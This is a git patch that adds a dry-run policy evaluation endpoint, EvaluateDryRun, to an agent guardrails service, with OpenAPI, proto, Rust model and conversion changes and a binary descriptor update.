@@ -1,0 +1,2505 @@
+# worktree: E:/guardrails-wt/issue-362
+# branch: fix/362-dry-run-policy-tester
+# base: ed29f93ad00acd845019303f68393703eca81890
+# apply: git checkout ed29f93ad00acd845019303f68393703eca81890 && git apply --index guardrails-wt-issue-362.patch
+diff --git a/contracts/proto/gen/openapi/grdr/api/verdict/v1alpha1/verdict.openapi.yaml b/contracts/proto/gen/openapi/grdr/api/verdict/v1alpha1/verdict.openapi.yaml
+index 1e3636dc35fc7fdb09cbbcb65d5c810f49b73a7a..b58af492b1850ad4b8a5ea5a3b5c5ad96e80b74d 100644
+--- a/contracts/proto/gen/openapi/grdr/api/verdict/v1alpha1/verdict.openapi.yaml
++++ b/contracts/proto/gen/openapi/grdr/api/verdict/v1alpha1/verdict.openapi.yaml
+@@ -82,6 +82,110 @@ paths:
+             application/json:
+               schema:
+                 $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.EvaluateBrowserResponse'
++  /grdr.api.verdict.v1alpha1.VerdictService/EvaluateDryRun:
++    get:
++      tags:
++        - grdr.api.verdict.v1alpha1.VerdictService
++      summary: EvaluateDryRun
++      description: Answers what the live policy, or a draft PolicyChange, would decide for an action. Records nothing and spends no grant.
++      operationId: grdr.api.verdict.v1alpha1.VerdictService.EvaluateDryRun.get
++      parameters:
++        - name: Connect-Protocol-Version
++          in: header
++          description: Define the version of the Connect protocol
++          schema:
++            $ref: '#/components/schemas/connect-protocol-version'
++          example: 1
++        - name: Connect-Timeout-Ms
++          in: header
++          description: Define the timeout, in ms
++          schema:
++            $ref: '#/components/schemas/connect-timeout-header'
++          example: 1000
++        - name: message
++          in: query
++          description: The URL-encoded message query parameter contains the JSON or binary serialized request message
++          content:
++            application/json:
++              schema:
++                $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.EvaluateDryRunRequest'
++        - name: encoding
++          in: query
++          description: Define which encoding or 'Message-Codec' to use
++          required: true
++          schema:
++            $ref: '#/components/schemas/encoding'
++          example: json
++        - name: base64
++          in: query
++          description: Specifies if the message query param is base64 encoded, which may be required for binary data
++          schema:
++            $ref: '#/components/schemas/base64'
++          example: false
++        - name: compression
++          in: query
++          description: Which compression algorithm to use for this request
++          schema:
++            $ref: '#/components/schemas/compression'
++          example: gzip
++        - name: connect
++          in: query
++          description: Define the version of the Connect protocol
++          required: true
++          schema:
++            $ref: '#/components/schemas/connect'
++          example: v1
++      responses:
++        default:
++          description: Error
++          content:
++            application/json:
++              schema:
++                $ref: '#/components/schemas/connect.error'
++        "200":
++          description: Success
++          content:
++            application/json:
++              schema:
++                $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.EvaluateDryRunResponse'
++    post:
++      tags:
++        - grdr.api.verdict.v1alpha1.VerdictService
++      summary: EvaluateDryRun
++      description: Answers what the live policy, or a draft PolicyChange, would decide for an action. Records nothing and spends no grant.
++      operationId: grdr.api.verdict.v1alpha1.VerdictService.EvaluateDryRun
++      parameters:
++        - name: Connect-Protocol-Version
++          in: header
++          description: Define the version of the Connect protocol
++          schema:
++            $ref: '#/components/schemas/connect-protocol-version'
++          example: 1
++        - name: Connect-Timeout-Ms
++          in: header
++          description: Define the timeout, in ms
++          schema:
++            $ref: '#/components/schemas/connect-timeout-header'
++          example: 1000
++      requestBody:
++        content:
++          application/json:
++            schema:
++              $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.EvaluateDryRunRequest'
++        required: true
++      responses:
++        default:
++          description: Error
++          content:
++            application/json:
++              schema:
++                $ref: '#/components/schemas/connect.error'
++        "200":
++          description: Success
++          content:
++            application/json:
++              schema:
++                $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.EvaluateDryRunResponse'
+   /grdr.api.verdict.v1alpha1.VerdictService/IngestBatch:
+     post:
+       tags:
+@@ -123,6 +227,28 @@ paths:
+                 $ref: '#/components/schemas/grdr.api.verdict.v1alpha1.IngestBatchResponse'
+ components:
+   schemas:
++    base64:
++      type: boolean
++      examples:
++        - false
++      title: base64
++      description: Specifies if the message query param is base64 encoded, which may be required for binary data
++    compression:
++      examples:
++        - gzip
++      title: compression
++      enum:
++        - identity
++        - gzip
++        - br
++      description: Which compression algorithm to use for this request
++    connect:
++      examples:
++        - v1
++      title: connect
++      enum:
++        - v1
++      description: Define the version of the Connect protocol
+     connect-protocol-version:
+       type: number
+       examples:
+@@ -189,6 +315,14 @@ components:
+           description: Deserialized error detail payload. The 'type' field indicates the schema. This field is for easier debugging and should not be relied upon for application logic.
+       additionalProperties: true
+       description: Contains an arbitrary serialized message along with a @type that describes the type of the serialized message, with an additional debug field for ConnectRPC error details.
++    encoding:
++      examples:
++        - json
++      title: encoding
++      enum:
++        - proto
++        - json
++      description: Define which encoding or 'Message-Codec' to use
+     grdr.api.verdict.v1alpha1.EvaluateBrowserRequest:
+       type: object
+       properties:
+@@ -249,6 +383,96 @@ components:
+       title: EvaluateBrowserResponse
+       additionalProperties: false
+       description: Response for EvaluateBrowser.
++    grdr.api.verdict.v1alpha1.EvaluateDryRunRequest:
++      type: object
++      properties:
++        sessionId:
++          type:
++            - string
++            - "null"
++          title: session_id
++          description: Optional existing session identifier whose rule state the test continues from on a copy.
++        deviceId:
++          type:
++            - string
++            - "null"
++          title: device_id
++          description: Optional enrolled device identifier, used to match grants issued for that device.
++        agentName:
++          type: string
++          title: agent_name
++          description: Agent harness name the action is tested as.
++        actionClass:
++          title: action_class
++          description: Classified action category.
++          $ref: '#/components/schemas/grdr.common.v1alpha1.ActionClass'
++        controlPoint:
++          oneOf:
++            - $ref: '#/components/schemas/grdr.common.v1alpha1.ControlPoint'
++            - type: "null"
++          title: control_point
++          description: Enforcement control point the action is tested at.
++        target:
++          type: string
++          title: target
++          description: Target path, host, URL, or MCP tool identifier.
++        policyChangeId:
++          type:
++            - string
++            - "null"
++          title: policy_change_id
++          description: PolicyChange whose draft rules are tested on top of the live policy; absent tests the live policy.
++      title: EvaluateDryRunRequest
++      additionalProperties: false
++      description: Request for EvaluateDryRun.
++    grdr.api.verdict.v1alpha1.EvaluateDryRunResponse:
++      type: object
++      properties:
++        verdict:
++          title: verdict
++          description: Verdict the action would receive.
++          $ref: '#/components/schemas/grdr.common.v1alpha1.Verdict'
++        wouldBe:
++          oneOf:
++            - $ref: '#/components/schemas/grdr.common.v1alpha1.Verdict'
++            - type: "null"
++          title: would_be
++          description: Counterfactual verdict if Watch mode were promoted.
++        ruleId:
++          type:
++            - string
++            - "null"
++          title: rule_id
++          description: Rule that decided the verdict.
++        packId:
++          type:
++            - string
++            - "null"
++          title: pack_id
++          description: Pack that holds the deciding rule.
++        modeApplied:
++          oneOf:
++            - $ref: '#/components/schemas/grdr.common.v1alpha1.Mode'
++            - type: "null"
++          title: mode_applied
++          description: Mode the deciding rule applied.
++        grantId:
++          type:
++            - string
++            - "null"
++          title: grant_id
++          description: Grant that would apply; the grant stays unspent.
++        reason:
++          type: string
++          title: reason
++          description: Human-readable reason explaining the verdict.
++        nextStep:
++          type: string
++          title: next_step
++          description: Actionable next step for the operator or agent.
++      title: EvaluateDryRunResponse
++      additionalProperties: false
++      description: Response for EvaluateDryRun.
+     grdr.api.verdict.v1alpha1.EvaluateRequest:
+       type: object
+       properties:
+diff --git a/contracts/proto/grdr/api/verdict/v1alpha1/verdict.proto b/contracts/proto/grdr/api/verdict/v1alpha1/verdict.proto
+index b638a6945b2b0138e8f77b18b71527d616d2e0e2..e2a9b632f71c453d70cd0a75551e678dd12195a2 100644
+--- a/contracts/proto/grdr/api/verdict/v1alpha1/verdict.proto
++++ b/contracts/proto/grdr/api/verdict/v1alpha1/verdict.proto
+@@ -1,7 +1,7 @@
+ // SPDX-License-Identifier: Apache-2.0
+ // SPDX-FileCopyrightText: The Guardrails ADR Authors
+ 
+-// Real-time policy decision evaluation and daemon telemetry batch ingest.
++// Real-time policy decision evaluation, dry-run action testing and daemon telemetry batch ingest.
+ syntax = "proto3";
+ 
+ package grdr.api.verdict.v1alpha1;
+@@ -38,6 +38,46 @@ message EvaluateResponse {
+   reserved 900 to 999;
+ }
+ 
++// Request for EvaluateDryRun.
++message EvaluateDryRunRequest {
++  // Optional existing session identifier whose rule state the test continues from on a copy.
++  optional string session_id = 1 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Optional enrolled device identifier, used to match grants issued for that device.
++  optional string device_id = 2 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Agent harness name the action is tested as.
++  string agent_name = 3 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Classified action category.
++  grdr.common.v1alpha1.ActionClass action_class = 4 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Enforcement control point the action is tested at.
++  optional grdr.common.v1alpha1.ControlPoint control_point = 5 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Target path, host, URL, or MCP tool identifier.
++  string target = 6 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_CONTENT, (grdr.common.v1alpha1.content_kind) = CONTENT_KIND_ARGUMENT, (grdr.common.v1alpha1.sealable) = true];
++  // PolicyChange whose draft rules are tested on top of the live policy; absent tests the live policy.
++  optional string policy_change_id = 7 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  reserved 900 to 999;
++}
++
++// Response for EvaluateDryRun.
++message EvaluateDryRunResponse {
++  // Verdict the action would receive.
++  grdr.common.v1alpha1.Verdict verdict = 1 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_DERIVED];
++  // Counterfactual verdict if Watch mode were promoted.
++  optional grdr.common.v1alpha1.Verdict would_be = 2 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_DERIVED];
++  // Rule that decided the verdict.
++  optional string rule_id = 3 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Pack that holds the deciding rule.
++  optional string pack_id = 4 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Mode the deciding rule applied.
++  optional grdr.common.v1alpha1.Mode mode_applied = 5 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Grant that would apply; the grant stays unspent.
++  optional string grant_id = 6 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  // Human-readable reason explaining the verdict.
++  string reason = 7 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_DERIVED];
++  // Actionable next step for the operator or agent.
++  string next_step = 8 [(grdr.common.v1alpha1.data_class) = DATA_CLASS_STRUCTURAL];
++  reserved 900 to 999;
++}
++
+ // Request for EvaluateBrowser.
+ message EvaluateBrowserRequest {
+   // Managed browser AI application identifier.
+@@ -100,6 +140,15 @@ service VerdictService {
+     option (grdr.common.v1alpha1.confirm) = CONFIRM_CLASS_NONE;
+   }
+ 
++  // Answers what the live policy, or a draft PolicyChange, would decide for an action. Records nothing and spends no grant.
++  rpc EvaluateDryRun(EvaluateDryRunRequest) returns (EvaluateDryRunResponse) {
++    option idempotency_level = NO_SIDE_EFFECTS;
++    option (grdr.common.v1alpha1.permission) = "verdict.evaluate";
++    option (grdr.common.v1alpha1.audit) = AUDIT_CLASS_READ;
++    option (grdr.common.v1alpha1.rate_class) = RATE_CLASS_INTERACTIVE;
++    option (grdr.common.v1alpha1.confirm) = CONFIRM_CLASS_NONE;
++  }
++
+   // Evaluates a managed browser AI upload or paste action.
+   rpc EvaluateBrowser(EvaluateBrowserRequest) returns (EvaluateBrowserResponse) {
+     option (grdr.common.v1alpha1.permission) = "verdict.evaluate";
+diff --git a/crates/grdr-model/src/api.rs b/crates/grdr-model/src/api.rs
+index 0560f991689dca70884289c9e4f4126eb76e2816..15a251db160d5910ad9e919f75a618e199a32e8d 100644
+--- a/crates/grdr-model/src/api.rs
++++ b/crates/grdr-model/src/api.rs
+@@ -11,6 +11,7 @@ use crate::domain::{
+     ActionClass, ApprovalGrade, AssuranceLevel, AssuranceRecord, ControlPoint, FindingLifecycle,
+     GrantScope, InstallProfile, KillScope, KillSwitchState, Mode, SessionLabel, Verdict,
+ };
++use crate::error::{CODE_INVALID_INPUT, CodedError};
+ use crate::identity::UserProfile;
+ use crate::key_purpose::KeyPurpose;
+ use crate::policy::{ActionAttempt, CompiledFloorTable, DecisionReceipt, PolicyPack, RuleMatch};
+@@ -391,29 +392,55 @@ impl StorageMode {
+     }
+ }
+ 
++fn non_blank(value: Option<String>) -> Option<String> {
++    value.filter(|v| !v.trim().is_empty())
++}
++
+ impl DecideInput {
++    /// Builds the attempt of a real control point, which must name its session and device: a
++    /// record that belongs to no device cannot be attributed. A missing device name shows the
++    /// device identifier.
+     pub fn into_attempt(
+         self,
+-        default_session: &str,
+-        default_device_id: &str,
+-        default_device_name: &str,
++        default_summary: &str,
++        now: Timestamp,
++    ) -> Result<ActionAttempt, CodedError> {
++        let (Some(session_id), Some(device_id)) = (
++            non_blank(self.session_id.clone()),
++            non_blank(self.device_id.clone()),
++        ) else {
++            return Err(CodedError::new(
++                CODE_INVALID_INPUT,
++                "An action attempt needs its session and device.",
++                "Send the session_id and device_id of the control point that saw the action.",
++            ));
++        };
++        let device_name = non_blank(self.device_name.clone()).unwrap_or_else(|| device_id.clone());
++        Ok(self.build_attempt(session_id, device_id, device_name, default_summary, now))
++    }
++
++    /// Builds the attempt of a dry run: no device is needed, and a session that is not named gets
++    /// a fresh identifier so no stored session state is read.
++    pub fn into_dry_run_attempt(self, default_summary: &str, now: Timestamp) -> ActionAttempt {
++        let session_id = non_blank(self.session_id.clone())
++            .unwrap_or_else(|| format!("dry_{}", Uuid::now_v7().simple()));
++        let device_id = non_blank(self.device_id.clone()).unwrap_or_default();
++        self.build_attempt(session_id, device_id, String::new(), default_summary, now)
++    }
++
++    fn build_attempt(
++        self,
++        session_id: String,
++        device_id: String,
++        device_name: String,
+         default_summary: &str,
+         now: Timestamp,
+     ) -> ActionAttempt {
+         ActionAttempt {
+             id: format!("att_{}", Uuid::now_v7().simple()),
+-            session_id: self
+-                .session_id
+-                .filter(|s| !s.trim().is_empty())
+-                .unwrap_or_else(|| default_session.into()),
+-            device_id: self
+-                .device_id
+-                .filter(|d| !d.trim().is_empty())
+-                .unwrap_or_else(|| default_device_id.into()),
+-            device_name: self
+-                .device_name
+-                .filter(|n| !n.trim().is_empty())
+-                .unwrap_or_else(|| default_device_name.into()),
++            session_id,
++            device_id,
++            device_name,
+             agent_name: if self.agent_name.trim().is_empty() {
+                 "claude-code".into()
+             } else {
+diff --git a/crates/grdr-model/src/proto_conv/api_ops.rs b/crates/grdr-model/src/proto_conv/api_ops.rs
+index 0684129221f60c967dbbce521502afa2625a676a..ae4e93739eae79a76826de616773e13562690e91 100644
+--- a/crates/grdr-model/src/proto_conv/api_ops.rs
++++ b/crates/grdr-model/src/proto_conv/api_ops.rs
+@@ -350,3 +350,16 @@ pub fn browser_eval_to_proto(
+         dlp_class: browser_dlp_to_proto(r.dlp_class),
+     }
+ }
++
++pub fn dry_run_to_proto(r: &crate::DecisionReceipt) -> api_pb::verdict::EvaluateDryRunResponse {
++    api_pb::verdict::EvaluateDryRunResponse {
++        verdict: verdict_to_proto(r.verdict),
++        would_be: r.would_be.map(verdict_to_proto),
++        rule_id: r.rule_id.clone(),
++        pack_id: r.pack_id.clone(),
++        mode_applied: r.mode_applied.map(mode_to_proto),
++        grant_id: r.grant_id.clone(),
++        reason: r.reason.clone(),
++        next_step: r.next_step.clone(),
++    }
++}
+diff --git a/crates/grdr-proto/descriptors/proto.binpb b/crates/grdr-proto/descriptors/proto.binpb
+index 50af457a173de0a5593022f31df5b4fbe1f82a71..4dcd85e7ea0a7df67e24aade0a77e68e30820df5 100644
+GIT binary patch
+delta 5437
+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
+GUjHvCN=>o=
+
+delta 2345
+zcmYjTO>7%Q81>GKckFT1ifw*c(<T;8^V7sQ#!W~Z*CfV?<hsuG593sd^4}zd)(s_;
+z6Dd-FBkF~LmMh}M2`L9I91#a3C_>zjKpa6T2M(Ng-|XzB2TOVLX5M@Iec$Zn<A<Za
+zKFvMYclOyn-xvGwefMkmMTPx0dGKXLcJhP!HTj6M@3=nRke?r1nwMFp``<z3dP2l@
+z9rcx?oFg6=F)v-y4}E#|;0IqmcGWq>1oOmDY)lU>%l-^=JU*1@QAbo<Fcyn@e3&KF
+zq!NSx^qpln_Q_vyw>F$S7VhF8yyGEC0Co84m`c!@#E%~m-8pY*2a;Jx_8UpKW%WPH
+z@&%tUhd?Ci;8Zpebs(CJM4do18;LU4<2lx^#*8Qf&}%C)4^eua+`y<cXAsR5&W8x1
+zxv{%8DGNk%<84cG;qg3EYSxJ2WM2QVB4-vE<9LRA>bY<qEb?9^M6~ftUx;9lKf7!#
+zcwmw5U$V4-P=UE>&RD>&px<AWm2t)dL<_Pz+y~J@`uPw+v~cQmD=Grf!s({gx1Dh{
+zjE-_oOvL8&<eD7Fa41bAdd*pGI$A{eC*TO=@uGgPCeQ1=V#=)*ZS_IGuxP6f1jC}O
+zJ|WZ6qOCq>)Y1|(M~x=zN}8|B5g!bJWKbv|h?Y7!Z4zo}sq2b)3UGmFsr#~}sikGs
+zqXvyAT3Xict;;@$QcKId{oy`{mWR%T2%_cTH7jacS{_-oG_`aZEuA-_I61AKuFH#y
+z+_ZGswiE~!)85JO6m2|pIz+IT?pd%Fwx!d(ElX2ND=5Z{v4CGif4U(rAUCzN5>*&I
+z;+3ev0-}|UOIFmjw9;9(qHz?XiuoQkqHw6{zMFDjkFz*Lt9HJDAX>Ha4Fu7uoo_;>
+zZB@*-Qe5z)$7fkrV33SKW;S(HrN|(Ov6xNSJ|$zQ{jArC3(JJ?L@jp3NvAVcH+FV6
+z^!GRA$su~KS|V+fgc-0pp8q8%0eQU6uBFdru5H{|*E_!@di39u$z+54>Pas=gV^=X
+zAPdeQcD?(msRbbuyME$|-Rz*I4fK!-ENB)Q`oX5Wu!z4=rA8_n?j!2O@eskHF<A@|
+zEE-eqSPMIQjnb~A87zEQTr?JVeqX1z<Xjc+Gg$bkT(}Pw{^&%AVBt@dLIex{!n@YO
+zPNHAFuOEFY$JGFe8TZ8X*bV*XmOPW8HeOEz7d&oi*hCHKwE*PtrXJju6(4_NU(;SF
+zAUHPdg#v<O(_Sb-rfyApq2lJ2wjf$FqR?sSZ?@&k9=++o(n2zrcpwP3?8E~>xYg4%
+zk3z@@w|ZYQa}>uME!a7Vn>kvra|8s+&Jh6WxPUqG6?0>rSj1N;{c7g2{@|9ZoWMl7
+z^lXcXF4a=Pjp3=q5?j~5-;(nbkygMjxkstKgdn$c%zUT_A@I`BWXPd^%c4Soi4(uj
+zCx{m8QP3;mm5Ba{Xj(X=SH)aJKPeDTD~J5rGsk}>nikM5*g2lqWN+&FZCSFxskWQ0
+zxlhC+_-5CL6{AXTzHB~@#39*M6x<1d(?Z}(^mgRz2oszZ4(VG_a7P5eY2}cA<C)_o
+zI4!K3;P^M7&ED2?cjOHloNia!HLq`kV+h{%%$JQ2g12*FGP*H$Mb*}f1;J?{a3*?3
+vOhvQ_P78<hTVf`npY%~lY2}c=7X@d+1i$yud|Tp|z%PlPI+$;#W<L8LsuTri
+
+diff --git a/crates/grdr-proto/src/api/verdict.rs b/crates/grdr-proto/src/api/verdict.rs
+index 4e821e731aa6ef76082994a8d1aef050d2fdf38a..e49151574e3789fdc48afd749440c439c0182720 100644
+--- a/crates/grdr-proto/src/api/verdict.rs
++++ b/crates/grdr-proto/src/api/verdict.rs
+@@ -5,7 +5,7 @@ use serde::{Deserialize, Serialize};
+ 
+ use crate::common::{
+     ActionAttempt, DecisionReceipt, action_class_serde, browser_dlp_class_serde,
+-    control_point_serde, verdict_serde,
++    control_point_serde, mode_serde, verdict_serde,
+ };
+ 
+ #[derive(Clone, PartialEq, Eq, prost::Message, Serialize, Deserialize)]
+@@ -42,6 +42,59 @@ pub struct EvaluateResponse {
+     pub receipt: Option<DecisionReceipt>,
+ }
+ 
++#[derive(Clone, PartialEq, Eq, prost::Message, Serialize, Deserialize)]
++#[serde(rename_all = "camelCase", default)]
++pub struct EvaluateDryRunRequest {
++    #[prost(string, optional, tag = "1")]
++    #[serde(alias = "session_id")]
++    pub session_id: Option<String>,
++    #[prost(string, optional, tag = "2")]
++    #[serde(alias = "device_id")]
++    pub device_id: Option<String>,
++    #[prost(string, tag = "3")]
++    #[serde(alias = "agent_name")]
++    pub agent_name: String,
++    #[prost(enumeration = "crate::common::ActionClass", tag = "4")]
++    #[serde(with = "action_class_serde", alias = "action_class")]
++    pub action_class: i32,
++    #[prost(enumeration = "crate::common::ControlPoint", optional, tag = "5")]
++    #[serde(with = "control_point_serde::opt", alias = "control_point")]
++    pub control_point: Option<i32>,
++    #[prost(string, tag = "6")]
++    pub target: String,
++    #[prost(string, optional, tag = "7")]
++    #[serde(alias = "policy_change_id")]
++    pub policy_change_id: Option<String>,
++}
++
++#[derive(Clone, PartialEq, Eq, prost::Message, Serialize, Deserialize)]
++#[serde(rename_all = "camelCase", default)]
++pub struct EvaluateDryRunResponse {
++    #[prost(enumeration = "crate::common::Verdict", tag = "1")]
++    #[serde(with = "verdict_serde")]
++    pub verdict: i32,
++    #[prost(enumeration = "crate::common::Verdict", optional, tag = "2")]
++    #[serde(with = "verdict_serde::opt", alias = "would_be")]
++    pub would_be: Option<i32>,
++    #[prost(string, optional, tag = "3")]
++    #[serde(alias = "rule_id")]
++    pub rule_id: Option<String>,
++    #[prost(string, optional, tag = "4")]
++    #[serde(alias = "pack_id")]
++    pub pack_id: Option<String>,
++    #[prost(enumeration = "crate::common::Mode", optional, tag = "5")]
++    #[serde(with = "mode_serde::opt", alias = "mode_applied")]
++    pub mode_applied: Option<i32>,
++    #[prost(string, optional, tag = "6")]
++    #[serde(alias = "grant_id")]
++    pub grant_id: Option<String>,
++    #[prost(string, tag = "7")]
++    pub reason: String,
++    #[prost(string, tag = "8")]
++    #[serde(alias = "next_step")]
++    pub next_step: String,
++}
++
+ #[derive(Clone, PartialEq, Eq, prost::Message, Serialize, Deserialize)]
